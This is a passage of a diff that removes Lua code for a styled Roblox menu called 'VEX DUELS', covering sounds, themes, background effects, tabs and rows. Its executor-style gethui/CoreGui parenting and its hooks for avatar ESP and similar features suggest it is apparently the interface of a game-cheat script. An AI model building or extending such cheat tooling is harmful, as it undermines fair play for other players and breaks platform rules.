-    tabs = {},
-    binds = {},
-    connections = {},
-    listening = false,
-    visible = false,
-    currentTab = nil,
-}
-
-local function create(className, properties, parent)
-    local instance = Instance.new(className)
-    for key, value in pairs(properties or {}) do
-        instance[key] = value
-    end
-    if parent then instance.Parent = parent end
-    return instance
-end
-
-local function addCorner(parent, radius)
-    create("UICorner", { CornerRadius = UDim.new(0, radius) }, parent)
-end
-
-local function addStroke(parent, color, thickness, transparency)
-    return create("UIStroke", {
-        Color = color,
-        Thickness = thickness or 1,
-        Transparency = transparency or 0,
-        ApplyStrokeMode = Enum.ApplyStrokeMode.Border,
-    }, parent)
-end
-
-local function addGloss(parent, radius, strength)
-    local gloss = create("Frame", {
-        Name = "Gloss",
-        Size = UDim2.new(1, 0, 0.5, 0),
-        BackgroundColor3 = Color3.new(1, 1, 1),
-        BorderSizePixel = 0,
-        Active = false,
-    }, parent)
-    addCorner(gloss, radius)
-    create("UIGradient", { Transparency = NumberSequence.new(strength, 1), Rotation = 90 }, gloss)
-    table.insert(Vex.glassFrames, gloss)
-end
-
-local function tween(instance, goal, info)
-    TweenService:Create(instance, info or FAST, goal):Play()
-end
-
--- ─── click sounds + ripple ───────────────────────────────────────────────────
--- Toggle sounds off any time with: _G._VexSoundsEnabled = false
--- If a sound ID is muted/removed by Roblox, swap the ID in SFX below.
-if _G._VexSoundsEnabled == nil then _G._VexSoundsEnabled = true end
--- Mechanical-keyboard feel: every press is two layers - a sharp high "click" plus a
--- low "thock" a few ms later - each clipped short, pitch-jittered, and EQ'd. Key-up
--- plays a tiny release tick. All layers reuse ONE base sample (change it below, or set
--- _G._VexSfxId = "rbxassetid://..." before running, to try a different sound).
-Vex.SFX_ID = _G._VexSfxId or "rbxassetid://6895079853"
-Vex.SFX = {
-    click   = { { speed = 2.10, vol = 0.30, cut = 0.07, eq = { 0, -4, 6 } },
-                { speed = 0.62, vol = 0.55, cut = 0.16, delay = 0.012, eq = { 7, -2, -12 } } },
-    release = { { speed = 2.70, vol = 0.14, cut = 0.05, eq = { 0, -6, 8 } } },
-    on      = { { speed = 2.50, vol = 0.32, cut = 0.07, eq = { 0, -4, 8 } },
-                { speed = 0.80, vol = 0.55, cut = 0.15, delay = 0.012, eq = { 6, -2, -10 } } },
-    off     = { { speed = 1.70, vol = 0.30, cut = 0.07, eq = { 0, -4, 5 } },
-                { speed = 0.50, vol = 0.60, cut = 0.17, delay = 0.012, eq = { 8, -2, -12 } } },
-    tab     = { { speed = 2.30, vol = 0.28, cut = 0.06, eq = { 0, -4, 7 } },
-                { speed = 0.72, vol = 0.48, cut = 0.13, delay = 0.010, eq = { 6, -2, -11 } } },
-    tick    = { { speed = 2.90, vol = 0.18, cut = 0.045, eq = { 0, -6, 8 } } },
-    open    = { { speed = 1.90, vol = 0.34, cut = 0.08, eq = { 0, -4, 6 } },
-                { speed = 0.45, vol = 0.75, cut = 0.22, delay = 0.016, eq = { 9, -2, -14 } } },
-    close   = { { speed = 1.50, vol = 0.30, cut = 0.08, eq = { 0, -4, 5 } },
-                { speed = 0.40, vol = 0.70, cut = 0.22, delay = 0.016, eq = { 9, -2, -14 } } },
-}
-local function playLayer(layer)
-    pcall(function()
-        local snd = Instance.new("Sound")
-        snd.Name = "VexUISound"
-        snd.SoundId = Vex.SFX_ID
-        snd.Volume = layer.vol
-        snd.PlaybackSpeed = layer.speed * (0.94 + math.random() * 0.12)
-        if layer.eq then
-            local eq = Instance.new("EqualizerSoundEffect")
-            eq.LowGain, eq.MidGain, eq.HighGain = layer.eq[1], layer.eq[2], layer.eq[3]
-            eq.Parent = snd
-        end
-        snd.Parent = SoundService
-        snd:Play()
-        task.delay(layer.cut or 0.15, function()
-            pcall(function() snd:Stop() end)
-            snd:Destroy()
-        end)
-    end)
-end
-function Vex.playSfx(kind)
-    if _G._VexSoundsEnabled == false then return end
-    local layers = Vex.SFX[kind] or Vex.SFX.click
-    for _, layer in ipairs(layers) do
-        if layer.delay then
-            task.delay(layer.delay, playLayer, layer)
-        else
-            playLayer(layer)
-        end
-    end
-end
-_G._VexPlaySfx = Vex.playSfx
-
-function Vex.ripple(button, x, y)
-    pcall(function()
-        button.ClipsDescendants = true
-        local abs, size = button.AbsolutePosition, button.AbsoluteSize
-        local dot = Instance.new("Frame")
-        dot.AnchorPoint = Vector2.new(0.5, 0.5)
-        dot.Position = UDim2.fromOffset((x or (abs.X + size.X / 2)) - abs.X, (y or (abs.Y + size.Y / 2)) - abs.Y)
-        dot.Size = UDim2.fromOffset(0, 0)
-        dot.BackgroundColor3 = Color3.new(1, 1, 1)
-        dot.BackgroundTransparency = 0.7
-        dot.BorderSizePixel = 0
-        dot.ZIndex = button.ZIndex + 1
-        local c = Instance.new("UICorner"); c.CornerRadius = UDim.new(1, 0); c.Parent = dot
-        dot.Parent = button
-        local d = math.max(size.X, size.Y) * 2.2
-        TweenService:Create(dot, TweenInfo.new(0.45, Enum.EasingStyle.Quad, Enum.EasingDirection.Out),
-            { Size = UDim2.fromOffset(d, d), BackgroundTransparency = 1 }):Play()
-        task.delay(0.5, function() dot:Destroy() end)
-    end)
-end
-
-local function track(connection)
-    table.insert(Vex.connections, connection)
-    return connection
-end
-
-local function addPress(button)
-    local scale = create("UIScale", { Scale = 1 }, button)
-    local function release()
-        tween(scale, { Scale = 1 }, POP)
-    end
-    button.MouseButton1Down:Connect(function(x, y)
-        tween(scale, { Scale = 0.94 }, FAST)
-        Vex.playSfx("click")
-        Vex.ripple(button, x, y)
-    end)
-    button.MouseButton1Up:Connect(function()
-        release()
-        Vex.playSfx("release")
-    end)
-    button.MouseLeave:Connect(release)
-end
-
--- parent resolution
-local guiParent = (gethui and gethui()) or game:GetService("CoreGui")
-if guiParent:FindFirstChild(GUI_NAME) then
-    guiParent[GUI_NAME]:Destroy()
-end
-if Lighting:FindFirstChild(DOF_NAME) then
-    Lighting[DOF_NAME]:Destroy()
-end
-local camera = workspace.CurrentCamera
-if camera and camera:FindFirstChild(BLUR_PART_NAME) then
-    camera[BLUR_PART_NAME]:Destroy()
-end
-
--- depth of field + glass blur part
-local dof = create("DepthOfFieldEffect", {
-    Name = DOF_NAME,
-    Enabled = false,
-    FarIntensity = 0,
-    NearIntensity = 1,
-    FocusDistance = 51.6,
-    InFocusRadius = 50,
-}, Lighting)
-
-local blurPart = create("Part", {
-    Name = BLUR_PART_NAME,
-    Anchored = true,
-    CanCollide = false,
-    CanQuery = false,
-    CanTouch = false,
-    CastShadow = false,
-    Material = Enum.Material.Glass,
-    Color = Color3.fromRGB(8, 8, 8),
-    Transparency = 1,
-    Size = Vector3.new(1, 1, 0.01),
-}, camera)
-
-local screenGui = create("ScreenGui", {
-    Name = GUI_NAME,
-    ResetOnSpawn = false,
-    ZIndexBehavior = Enum.ZIndexBehavior.Sibling,
-    IgnoreGuiInset = true,
-}, guiParent)
-
--- toast
-local toastHolder = create("Frame", {
-    AnchorPoint = Vector2.new(0.5, 1),
-    Position = UDim2.new(0.5, 0, 1, -24),
-    Size = UDim2.fromOffset(260, 220),
-    BackgroundTransparency = 1,
-}, screenGui)
-create("UIListLayout", {
-    VerticalAlignment = Enum.VerticalAlignment.Bottom,
-    HorizontalAlignment = Enum.HorizontalAlignment.Center,
-    Padding = UDim.new(0, 6),
-}, toastHolder)
-
-local function notify(text)
-    local toast = create("Frame", {
-        Size = UDim2.fromOffset(240, 0),
-        BackgroundColor3 = Color3.fromRGB(16, 16, 16),
-        BackgroundTransparency = 0.1,
-        BorderSizePixel = 0,
-        ClipsDescendants = true,
-    }, toastHolder)
-    addCorner(toast, 10)
-    addStroke(toast, THEME.stroke, 1, 0.5)
-    local bar = create("Frame", {
-        Position = UDim2.fromOffset(8, 8),
-        Size = UDim2.new(0, 3, 1, -16),
-        BackgroundColor3 = THEME.accent,
-        BorderSizePixel = 0,
-    }, toast)
-    addCorner(bar, 2)
-    create("TextLabel", {
-        Position = UDim2.fromOffset(20, 0),
-        Size = UDim2.new(1, -28, 0, 34),
-        BackgroundTransparency = 1,
-        Text = text,
-        TextSize = 12,
-        Font = Enum.Font.GothamMedium,
-        TextColor3 = THEME.text,
-        TextXAlignment = Enum.TextXAlignment.Left,
-    }, toast)
-    tween(toast, { Size = UDim2.fromOffset(240, 34) }, POP)
-    task.delay(1.6, function()
-        tween(toast, { Size = UDim2.fromOffset(240, 0), BackgroundTransparency = 1 })
-        task.wait(0.2)
-        toast:Destroy()
-    end)
-end
-
--- root + shadow
-local root = create("Frame", {
-    Name = "Root",
-    Size = UDim2.fromOffset(WINDOW_WIDTH, WINDOW_HEIGHT),
-    Position = UDim2.new(0.5, -WINDOW_WIDTH / 2, 0.5, -WINDOW_HEIGHT / 2),
-    BackgroundTransparency = 1,
-    Visible = false,
-}, screenGui)
-local DEFAULT_UI_SCALE = isMobile and (isTablet and 0.85 or 0.78) or 0.88
-local rootScale = create("UIScale", { Scale = DEFAULT_UI_SCALE }, root)
--- the user's chosen UI Scale; open/close/drag animations are relative to this, never a hard 1
-local function uiBaseScale() return tonumber(_G._VexDuelsUIScale) or DEFAULT_UI_SCALE end
-
-create("ImageLabel", {
-    Name = "Shadow",
-    AnchorPoint = Vector2.new(0.5, 0.5),
-    Position = UDim2.fromScale(0.5, 0.5),
-    Size = UDim2.new(1, 56, 1, 56),
-    BackgroundTransparency = 1,
-    Image = SHADOW_IMAGE,
-    ImageColor3 = Color3.new(0, 0, 0),
-    ImageTransparency = 0.45,
-    ScaleType = Enum.ScaleType.Slice,
-    SliceCenter = Rect.new(49, 49, 450, 450),
-    ZIndex = 0,
-}, root)
-
-local main = create("Frame", {
-    Name = "Main",
-    Size = UDim2.fromScale(1, 1),
-    BackgroundColor3 = Color3.new(1, 1, 1),
-    BackgroundTransparency = 1,
-    BorderSizePixel = 0,
-    ClipsDescendants = true,
-}, root)
-addCorner(main, 18)
-
-local mainShade = create("UIGradient", {
-    Color = ColorSequence.new(Color3.fromRGB(34, 34, 34), Color3.fromRGB(6, 6, 6)),
-    Rotation = 90,
-}, main)
-table.insert(Vex.shades, mainShade)
-
-local rimStroke = addStroke(main, Color3.new(1, 1, 1), 1.5, 0.1)
-local rimGradient = create("UIGradient", {
-    Color = ColorSequence.new({
-        ColorSequenceKeypoint.new(0, Color3.fromRGB(60, 60, 60)),
-        ColorSequenceKeypoint.new(0.5, THEME.accent),
-        ColorSequenceKeypoint.new(1, Color3.fromRGB(60, 60, 60)),
-    }),
-}, rimStroke)
-addGloss(main, 18, 0.94)
-
--- ─── background effect + dual gradient colour (customizable) ──────────────────
-local ACCENT_PRESETS = {
-    White  = Color3.fromRGB(236, 238, 242), Red    = Color3.fromRGB(238, 90, 100),
-    Orange = Color3.fromRGB(240, 156, 84),  Yellow = Color3.fromRGB(236, 208, 100),
-    Green  = Color3.fromRGB(100, 212, 142), Cyan   = Color3.fromRGB(96, 202, 224),
-    Blue   = Color3.fromRGB(104, 150, 246), Purple = Color3.fromRGB(160, 126, 240),
-    Pink   = Color3.fromRGB(238, 126, 186),
-    Slate  = Color3.fromRGB(126, 134, 156), Steel  = Color3.fromRGB(104, 112, 128),
-    BabyBlue = Color3.fromRGB(144, 202, 255), BabyPink = Color3.fromRGB(255, 166, 208),
-}
--- old saved configs may still reference these names
-ACCENT_PRESETS.Black    = ACCENT_PRESETS.Slate
-ACCENT_PRESETS.Graphite = ACCENT_PRESETS.Steel
-local THEME_PRESETS = {
-    { name = "Default",   c1 = "White",  c2 = "Blue" },
-    { name = "Black",     c1 = "Slate",  c2 = "Steel" },
-    { name = "Crimson",   c1 = "Red",    c2 = "Orange" },
-    { name = "Ocean",     c1 = "Blue",   c2 = "Cyan" },
-    { name = "Forest",    c1 = "Green",  c2 = "Cyan" },
-    { name = "Royal",     c1 = "Purple", c2 = "Pink" },
-    { name = "Gold",      c1 = "Yellow", c2 = "Orange" },
-    { name = "Gay Kash",  c1 = "BabyBlue", c2 = "BabyPink" },
-    { name = "Monochrome",c1 = "White",  c2 = "Steel" },
-}
-local function presetByName(name)
-    for _, p in ipairs(THEME_PRESETS) do if p.name == name then return p end end
-    return THEME_PRESETS[1]
-end
-_G._VexDuelsThemeName = _G._VexDuelsThemeName or "Default"
-local function applyThemePreset(name)
-    local preset = presetByName(name)
-    _G._VexDuelsThemeName = preset.name
-    _G._VexDuelsAccent1Name = preset.c1
-    _G._VexDuelsAccent2Name = preset.c2
-end
-applyThemePreset(_G._VexDuelsThemeName)
-_G._VexDuelsAccent1Name = _G._VexDuelsAccent1Name or "White"
-_G._VexDuelsAccent2Name = _G._VexDuelsAccent2Name or "Blue"
-local function accent1() return ACCENT_PRESETS[_G._VexDuelsAccent1Name] or ACCENT_PRESETS.White end
-local function accent2() return ACCENT_PRESETS[_G._VexDuelsAccent2Name] or ACCENT_PRESETS.Blue end
-
-local bgFX = create("Frame", {
-    Name = "BgFX",
-    Size = UDim2.fromScale(1, 1),
-    BackgroundTransparency = 1,
-    ClipsDescendants = true,
-    ZIndex = 1,
-}, main)
-addCorner(bgFX, 18)
-
-local bgFXState = { kind = "None", items = {}, conn = nil }
-local function bgFXClear()
-    if bgFXState.conn then bgFXState.conn:Disconnect(); bgFXState.conn = nil end
-    for _, item in ipairs(bgFXState.items) do pcall(function() item:Destroy() end) end
-    bgFXState.items = {}
-end
-
-local function bgFXBuildParticles()
-    local t = 0
-    local dots = {}
-    for i = 1, 22 do
-        local d = create("Frame", {
-            Size = UDim2.fromOffset(3, 3),
-            Position = UDim2.fromScale(math.random(), math.random()),
-            BackgroundColor3 = (i % 2 == 0) and accent1() or accent2(),
-            BackgroundTransparency = 0.55,
-            BorderSizePixel = 0,
-        }, bgFX)
-        addCorner(d, 2)
-        table.insert(bgFXState.items, d)
-        dots[i] = { inst = d, phase = math.random() * 6.28, speed = 0.15 + math.random() * 0.25,
-            ox = math.random(), oy = math.random() }
-    end
-    bgFXState.conn = RunService.RenderStepped:Connect(function(dt)
-        t = t + dt
-        for _, d in ipairs(dots) do
-            local x = (d.ox + math.sin(t * d.speed + d.phase) * 0.05) % 1
-            local y = (d.oy - t * d.speed * 0.05) % 1
-            d.inst.Position = UDim2.fromScale(x, y)
-        end
-    end)
-end
-
-local function bgFXBuildStarfield()
-    local t = 0
-    local stars = {}
-    for i = 1, 35 do
-        local s2 = create("Frame", {
-            Size = UDim2.fromOffset(2, 2),
-            Position = UDim2.fromScale(math.random(), math.random()),
-            BackgroundColor3 = Color3.new(1, 1, 1),
-            BackgroundTransparency = 0.5,
-            BorderSizePixel = 0,
-        }, bgFX)
-        addCorner(s2, 1)
-        table.insert(bgFXState.items, s2)
-        stars[i] = { inst = s2, phase = math.random() * 6.28, speed = 1 + math.random() * 2 }
-    end
-    bgFXState.conn = RunService.RenderStepped:Connect(function(dt)
-        t = t + dt
-        for _, s2 in ipairs(stars) do
-            s2.inst.BackgroundTransparency = 0.35 + math.sin(t * s2.speed + s2.phase) * 0.35
-        end
-    end)
-end
-
-local function bgFXBuildGrid()
-    local lines = {}
-    for i = 1, 7 do
-        local l = create("Frame", {
-            Size = UDim2.new(1, 0, 0, 1),
-            Position = UDim2.fromScale(0, i / 8),
-            BackgroundColor3 = accent1(),
-            BackgroundTransparency = 0.88,
-            BorderSizePixel = 0,
-        }, bgFX)
-        table.insert(bgFXState.items, l)
-        lines[#lines + 1] = l
-    end
-    local scan = create("Frame", {
-        Size = UDim2.new(0, 2, 1, 0),
-        Position = UDim2.fromScale(0, 0),
-        BackgroundColor3 = accent2(),
-        BackgroundTransparency = 0.25,
-        BorderSizePixel = 0,
-    }, bgFX)
-    table.insert(bgFXState.items, scan)
-    local t = 0
-    bgFXState.conn = RunService.RenderStepped:Connect(function(dt)
-        t = t + dt
-        scan.Position = UDim2.fromScale((t * 0.09) % 1, 0)
-    end)
-end
-
-local function bgFXBuildWaves()
-    local wave = create("Frame", {
-        Size = UDim2.new(1.6, 0, 1.6, 0),
-        Position = UDim2.fromScale(-0.3, -0.3),
-        BackgroundColor3 = accent1(),
-        BackgroundTransparency = 0.9,
-        BorderSizePixel = 0,
-    }, bgFX)
-    addCorner(wave, 999)
-    local grad = create("UIGradient", {
-        Color = ColorSequence.new(accent1(), accent2()),
-        Transparency = NumberSequence.new(0.85, 1),
-    }, wave)
-    table.insert(bgFXState.items, wave)
-    local t = 0
-    bgFXState.conn = RunService.RenderStepped:Connect(function(dt)
-        t = t + dt
-        grad.Rotation = (t * 18) % 360
-        wave.Rotation = math.sin(t * 0.3) * 6
-    end)
-end
-
-local function bgFXBuildPulse()
-    local glow = create("Frame", {
-        AnchorPoint = Vector2.new(0.5, 0.5),
-        Position = UDim2.fromScale(0.5, 0.5),
-        Size = UDim2.fromScale(0.7, 0.7),
-        BackgroundColor3 = accent1(),
-        BackgroundTransparency = 0.9,
-        BorderSizePixel = 0,
-    }, bgFX)
-    addCorner(glow, 999)
-    local grad = create("UIGradient", {
-        Color = ColorSequence.new(accent2(), accent1()),
-        Rotation = 90,
-    }, glow)
-    table.insert(bgFXState.items, glow)
-    local t = 0
-    bgFXState.conn = RunService.RenderStepped:Connect(function(dt)
-        t = t + dt
-        local s3 = 0.55 + math.sin(t * 1.1) * 0.12
-        glow.Size = UDim2.fromScale(s3, s3)
-        glow.BackgroundTransparency = 0.88 + math.sin(t * 1.1) * 0.06
-    end)
-end
-
-local BG_EFFECTS = {
-    ["None"] = function() end,
-    ["Particles"] = bgFXBuildParticles,
-    ["Starfield"] = bgFXBuildStarfield,
-    ["Grid Scan"] = bgFXBuildGrid,
-    ["Soft Waves"] = bgFXBuildWaves,
-    ["Pulse Glow"] = bgFXBuildPulse,
-}
-
-function Vex.setBackgroundEffect(name)
-    if not BG_EFFECTS[name] then name = "None" end
-    bgFXClear()
-    bgFXState.kind = name
-    _G._VexDuelsBgEffect = name
-    BG_EFFECTS[name]()
-end
-
-local function _closeColor(a, b)
-    if typeof(a) ~= "Color3" or typeof(b) ~= "Color3" then return false end
-    -- tight tolerance (~0.4 of one 0-255 step): only things that were set to the accent itself
-    return math.abs(a.R - b.R) < 0.004 and math.abs(a.G - b.G) < 0.004 and math.abs(a.B - b.B) < 0.004
-end
-local function _retintAccent(oldColor, newColor)
-    if _closeColor(oldColor, newColor) then return end
-    for _, obj in ipairs(screenGui:GetDescendants()) do
-        pcall(function()
-            if obj:IsA("UIStroke") then
-                if _closeColor(obj.Color, oldColor) then obj.Color = newColor end
-            elseif obj:IsA("ImageLabel") or obj:IsA("ImageButton") then
-                if _closeColor(obj.ImageColor3, oldColor) then obj.ImageColor3 = newColor end
-                if _closeColor(obj.BackgroundColor3, oldColor) then obj.BackgroundColor3 = newColor end
-            elseif obj:IsA("GuiObject") then
-                if _closeColor(obj.BackgroundColor3, oldColor) then obj.BackgroundColor3 = newColor end
-                if (obj:IsA("TextLabel") or obj:IsA("TextButton") or obj:IsA("TextBox"))
-                    and _closeColor(obj.TextColor3, oldColor) then
-                    obj.TextColor3 = newColor
-                end
-            end
-        end)
-    end
-end
-
-function Vex.applyAccentColors()
-    local c1, c2 = accent1(), accent2()
-    local oldAccent = THEME.accent
-    _retintAccent(oldAccent, c1)
-    THEME.accent = c1
-    ACC = c1
-    _G._VexDuelsAccent = c1
-    rimGradient.Color = ColorSequence.new({
-        ColorSequenceKeypoint.new(0, c2),
-        ColorSequenceKeypoint.new(0.5, c1),
-        ColorSequenceKeypoint.new(1, c2),
-    })
-    mainShade.Color = ColorSequence.new({
-        ColorSequenceKeypoint.new(0, Color3.fromRGB(14, 14, 16):Lerp(c1, 0.12)),
-        ColorSequenceKeypoint.new(1, Color3.fromRGB(5, 5, 6):Lerp(c2, 0.08)),
-    })
-    if bgFXState.kind ~= "None" then Vex.setBackgroundEffect(bgFXState.kind) end
-    if _G._VexDuelsSetTagColor then pcall(_G._VexDuelsSetTagColor, c1) end
-    if _G._VexDuelsRefreshAvatarESPColor then pcall(_G._VexDuelsRefreshAvatarESPColor) end
-    if _G._VexDuelsRefreshRagdollCDColor then pcall(_G._VexDuelsRefreshRagdollCDColor) end
-end
-
-local canvas = create("CanvasGroup", {
-    Name = "Canvas",
-    Size = UDim2.fromScale(1, 1),
-    BackgroundTransparency = 1,
-    GroupTransparency = 1,
-}, main)
-
--- header
-local header = create("Frame", {
-    Name = "Header",
-    Size = UDim2.new(1, 0, 0, HEADER_HEIGHT),
-    BackgroundTransparency = 1,
-}, canvas)
-
-local logo = create("Frame", {
-    Size = UDim2.fromOffset(34, 34),
-    Position = UDim2.fromOffset(14, 12),
-    BackgroundColor3 = Color3.new(1, 1, 1),
-    BorderSizePixel = 0,
-}, header)
-addCorner(logo, 12)
-create("UIGradient", {
-    Color = ColorSequence.new(THEME.accent, THEME.accentDark),
-    Rotation = 55,
-}, logo)
-create("TextLabel", {
-    Size = UDim2.fromScale(1, 1),
-    BackgroundTransparency = 1,
-    Text = "V",
-    TextSize = 22,
-    Font = Enum.Font.GothamBlack,
-    TextColor3 = Color3.fromRGB(12, 12, 12),
-}, logo)
-create("TextLabel", {
-    Position = UDim2.fromOffset(58, 10),
-    Size = UDim2.fromOffset(160, 22),
-    BackgroundTransparency = 1,
-    Text = "VEX DUELS",
-    TextSize = 16,
-    Font = Enum.Font.GothamBlack,
-    TextColor3 = THEME.text,
-    TextXAlignment = Enum.TextXAlignment.Left,
-}, header)
-create("TextLabel", {
-    Position = UDim2.fromOffset(58, 30),
-    Size = UDim2.fromOffset(160, 16),
-    BackgroundTransparency = 1,
-    Text = "discord.gg/vex",
-    TextSize = 11,
-    Font = Enum.Font.Gotham,
-    TextColor3 = THEME.subText,
-    TextXAlignment = Enum.TextXAlignment.Left,
-}, header)
-
-local function createHeaderButton(text, offsetX)
-    local button = create("TextButton", {
-        Size = UDim2.fromOffset(30, 30),
-        Position = UDim2.new(1, offsetX, 0, 14),
-        BackgroundColor3 = THEME.field,
-        BackgroundTransparency = 0.3,
-        AutoButtonColor = false,
-        Text = text,
-        TextSize = 12,
-        Font = Enum.Font.GothamBold,
-        TextColor3 = THEME.subText,
-    }, header)
-    addCorner(button, 15)
-    addStroke(button, THEME.stroke, 1, 0.6)
-    addPress(button)
-    button.MouseEnter:Connect(function()
-        tween(button, { BackgroundTransparency = 0, TextColor3 = THEME.text })
-    end)
-    button.MouseLeave:Connect(function()
-        tween(button, { BackgroundTransparency = 0.3, TextColor3 = THEME.subText })
-    end)
-    return button
-end
-
-local minimizeButton = createHeaderButton("—", -46)
-
-_G._VynxUILocked = _G._VynxUILocked or false
--- the lock lives in Settings > Interface now; this hook keeps the toggle in sync after a config load
-_G._VynxRefreshHdrLockIcon = function()
-    if Vex.silent and Vex.silent.uiLocked then
-        pcall(Vex.silent.uiLocked, _G._VynxUILocked == true)
-    end
-end
-
--- body
-local body = create("Frame", {
-    Name = "Body",
-    Position = UDim2.fromOffset(0, HEADER_HEIGHT),
-    Size = UDim2.new(1, 0, 1, -HEADER_HEIGHT),
-    BackgroundTransparency = 1,
-}, canvas)
-
-local tabBar = create("Frame", {
-    Position = UDim2.fromOffset(16, 0),
-    Size = UDim2.new(1, -28, 0, 34),
-    BackgroundColor3 = Color3.fromRGB(8, 8, 8),
-    BackgroundTransparency = 0.35,
-    BorderSizePixel = 0,
-}, body)
-addCorner(tabBar, 12)
-addStroke(tabBar, THEME.stroke, 1, 0.7)
-
-local indicator = create("Frame", {
-    Size = UDim2.new(1 / TAB_COUNT, -6, 1, -6),
-    Position = UDim2.new(0, 3, 0, 3),
-    BackgroundColor3 = THEME.accent,
-    BackgroundTransparency = 0.85,
-    BorderSizePixel = 0,
-}, tabBar)
-addCorner(indicator, 9)
-addStroke(indicator, THEME.accent, 1, 0.55)
-
-local content = create("Frame", {
-    Position = UDim2.fromOffset(14, 44),
-    Size = UDim2.new(1, -28, 1, -44 - FOOTER_HEIGHT - 4),
-    BackgroundTransparency = 1,
-    ClipsDescendants = true,
-}, body)
-
-local footer = create("Frame", {
-    Position = UDim2.new(0, 0, 1, -FOOTER_HEIGHT),
-    Size = UDim2.new(1, 0, 0, FOOTER_HEIGHT),
-    BackgroundTransparency = 1,
-}, body)
-create("Frame", {
-    Position = UDim2.fromOffset(16, 0),
-    Size = UDim2.new(1, -32, 0, 1),
-    BackgroundColor3 = THEME.stroke,
-    BackgroundTransparency = 0.6,
-    BorderSizePixel = 0,
-}, footer)
-local statsLabel = create("TextLabel", {
-    Position = UDim2.fromOffset(16, 1),
-    Size = UDim2.new(0.5, -16, 1, -1),
-    BackgroundTransparency = 1,
-    Text = "",
-    TextSize = 11,
-    Font = Enum.Font.GothamMedium,
-    TextColor3 = THEME.subText,
-    TextXAlignment = Enum.TextXAlignment.Left,
-}, footer)
-local hintLabel = create("TextLabel", {
-    Position = UDim2.new(0.5, 0, 0, 1),
-    Size = UDim2.new(0.5, -16, 1, -1),
-    BackgroundTransparency = 1,
-    Text = "RightShift to toggle",
-    TextSize = 11,
-    Font = Enum.Font.Gotham,
-    TextColor3 = THEME.subText,
-    TextXAlignment = Enum.TextXAlignment.Right,
-}, footer)
-
-local function selectTab(name, instant)
-    if Vex.currentTab == name and not instant then return end
-    Vex.currentTab = name
-    for tabName, tab in pairs(Vex.tabs) do
-        local active = tabName == name
-        tween(tab.button, { TextColor3 = active and THEME.text or THEME.subText })
-        if not active then
-            tab.group.Visible = false
-        else
-            tab.group.Visible = true
-            if instant then
-                indicator.Position = tab.position
-            else
-                tab.group.GroupTransparency = 1
-                tab.group.Position = UDim2.fromOffset(0, 14)
-                tween(tab.group, { GroupTransparency = 0, Position = UDim2.fromOffset(0, 0) }, MEDIUM)
-                tween(indicator, { Position = tab.position }, POP)
-            end
-        end
-    end
-end
-
-local function createTab(name, order)
-    local position = UDim2.new((order - 1) / TAB_COUNT, 3, 0, 3)
-    local button = create("TextButton", {
-        Size = UDim2.new(1 / TAB_COUNT, 0, 1, 0),
-        Position = UDim2.new((order - 1) / TAB_COUNT, 0, 0, 0),
-        BackgroundTransparency = 1,
-        AutoButtonColor = false,
-        Text = name,
-        TextSize = 11,
-        Font = Enum.Font.GothamBold,
-        TextColor3 = THEME.subText,
-        ZIndex = 2,
-    }, tabBar)
-    local group = create("CanvasGroup", {
-        Size = UDim2.fromScale(1, 1),
-        BackgroundTransparency = 1,
-        Visible = false,
-    }, content)
-    local page = create("ScrollingFrame", {
-        Size = UDim2.fromScale(1, 1),
-        BackgroundTransparency = 1,
-        BorderSizePixel = 0,
-        ScrollBarThickness = 3,
-        ScrollBarImageColor3 = THEME.stroke,
-        CanvasSize = UDim2.new(),
-        AutomaticCanvasSize = Enum.AutomaticSize.Y,
-        ScrollingDirection = Enum.ScrollingDirection.Y,
-    }, group)
-    create("UIListLayout", {
-        Padding = UDim.new(0, 5),
-        SortOrder = Enum.SortOrder.LayoutOrder,
-    }, page)
-    create("UIPadding", { PaddingRight = UDim.new(0, 8), PaddingBottom = UDim.new(0, 8) }, page)
-    addPress(button)
-    button.MouseButton1Click:Connect(function()
-        selectTab(name)
-    end)
-    Vex.tabs[name] = { button = button, group = group, page = page, position = position }
-    return page
-end
-
-local function addSection(page, text)
-    local holder = create("Frame", {
-        Size = UDim2.new(1, 0, 0, 22),
-        BackgroundTransparency = 1,
-    }, page)
-    local dot = create("Frame", {
-        AnchorPoint = Vector2.new(0, 0.5),
-        Position = UDim2.new(0, 2, 0.5, 2),
-        Size = UDim2.fromOffset(5, 5),
-        BackgroundColor3 = THEME.accent,
-        BorderSizePixel = 0,
-    }, holder)
-    addCorner(dot, 3)
-    local label = create("TextLabel", {
-        Position = UDim2.fromOffset(14, 2),
-        Size = UDim2.new(0, 0, 1, 0),
-        AutomaticSize = Enum.AutomaticSize.X,
-        BackgroundTransparency = 1,
-        Text = string.upper(text),
-        TextSize = 11,
-        Font = Enum.Font.GothamBold,
-        TextColor3 = THEME.subText,
-        TextXAlignment = Enum.TextXAlignment.Left,
-    }, holder)
-    local rule = create("Frame", {
-        AnchorPoint = Vector2.new(0, 0.5),
-        Position = UDim2.new(0, 0, 0.5, 2),
-        Size = UDim2.new(1, -150, 0, 1),
-        BackgroundColor3 = THEME.stroke,
-        BorderSizePixel = 0,
-    }, holder)
-    create("UIGradient", { Transparency = NumberSequence.new(0.5, 1) }, rule)
-    local function placeRule()
-        rule.Position = UDim2.new(0, label.AbsoluteSize.X + 24, 0.5, 2)
-        rule.Size = UDim2.new(1, -(label.AbsoluteSize.X + 24), 0, 1)
-    end
-    label:GetPropertyChangedSignal("AbsoluteSize"):Connect(placeRule)
-    task.defer(placeRule)
-end
-
-local function addRow(page, text)
-    local row = create("Frame", {
-        Size = UDim2.new(1, 0, 0, 34),
-        BackgroundColor3 = THEME.row,
-        BackgroundTransparency = 0.3,
-        BorderSizePixel = 0,
-    }, page)
-    addCorner(row, 11)
-    addGloss(row, 11, 0.95)
-    local rowStroke = addStroke(row, THEME.stroke, 1, 0.65)
-    table.insert(Vex.rows, { row = row, stroke = rowStroke })
-    row.MouseEnter:Connect(function()
-        tween(rowStroke, { Color = THEME.accent, Transparency = 0.5 })
-        tween(row, { BackgroundTransparency = 0.18 })
-    end)
-    row.MouseLeave:Connect(function()
-        tween(rowStroke, { Color = THEME.stroke, Transparency = 0.65 })
-        tween(row, { BackgroundTransparency = 0.3 })
-    end)
-    local rowLabel = create("TextLabel", {
-        Position = UDim2.fromOffset(14, 0),
-        Size = UDim2.new(1, -120, 1, 0),
-        BackgroundTransparency = 1,
-        Text = text,
-        TextSize = 13,
-        Font = Enum.Font.GothamMedium,
-        TextColor3 = THEME.text,
-        TextXAlignment = Enum.TextXAlignment.Left,
-        TextTruncate = Enum.TextTruncate.AtEnd,
-    }, row)
-    local container = create("Frame", {
-        AnchorPoint = Vector2.new(1, 0.5),
-        Position = UDim2.new(1, -10, 0.5, 0),
